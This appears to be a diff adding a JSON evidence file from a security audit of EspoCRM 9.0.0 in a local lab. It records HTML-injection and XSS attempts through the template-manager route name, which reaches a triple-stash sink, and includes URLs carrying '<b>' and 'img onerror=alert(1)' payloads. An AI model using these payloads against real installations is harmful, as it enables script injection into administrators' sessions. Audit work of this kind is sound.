@@ -1,0 +1,52 @@
+{
+  "finding": "L7",
+  "capturedUtc": "2026-12-01T11:21:08+00:00",
+  "target": "EspoCRM 9.0.0 (commit edc39c2), http://localhost:8080, local test lab",
+  "cspEnforced": true,
+  "bypassCSP": false,
+  "user": "admin",
+  "sink": "client/res/templates/admin/template-manager/edit.tpl:2 <h4>{{{title}}}</h4> (triple-stash); title built edit.js:72-89",
+  "vectors": {
+    "vector1_htmlinjection_closedtag": {
+      "routeName": "notePost_<b>INJ77</b>",
+      "url": "http://localhost:8080/#Admin/templateManager/name=notePost_<b>INJ77</b>",
+      "error": "Page.wait_for_selector: Timeout 20000ms exceeded.",
+      "dialogsFired": 0,
+      "dialogs": [],
+      "cspViolations": [],
+      "consoleErrorsWarnings": []
+    },
+    "vector1b_htmlinjection_noslash": {
+      "routeName": "notePost_<b>INJ77",
+      "url": "http://localhost:8080/#Admin/templateManager/name=notePost_<b>INJ77",
+      "titleOuterHTML": "<h4>Note about Post · <b>INJ77</b></h4>",
+      "titleTextContent": "Note about Post · INJ77",
+      "liveBoldWithINJ77": true,
+      "liveImgOnerrorInTitle": 0,
+      "childElementTags": [
+        "b"
+      ],
+      "dialogsFired": 0,
+      "dialogs": [],
+      "cspViolations": [],
+      "consoleErrorsWarnings": []
+    },
+    "vector2_xss_attempt": {
+      "routeName": "notePost_<img src=x onerror=alert(1)>",
+      "url": "http://localhost:8080/#Admin/templateManager/name=notePost_<img src=x onerror=alert(1)>",
+      "titleOuterHTML": "<h4>Note about Post · <img src<=\"\" h4=\"\">\n</h4>",
+      "titleTextContent": "Note about Post · \n",
+      "liveBoldWithINJ77": false,
+      "liveImgOnerrorInTitle": 0,
+      "childElementTags": [
+        "img"
+      ],
+      "dialogsFired": 0,
+      "dialogs": [],
+      "cspViolations": [],
+      "consoleErrorsWarnings": []
+    }
+  },
+  "browser": "Microsoft Edge (headless) 158.0.4370.45",
+  "cspHeader": "script-src 'self' 'nonce-018425c3bca5c9447ea5901258e2b655' 'unsafe-eval' https://maps.googleapis.com; frame-ancestors 'self'"
+}
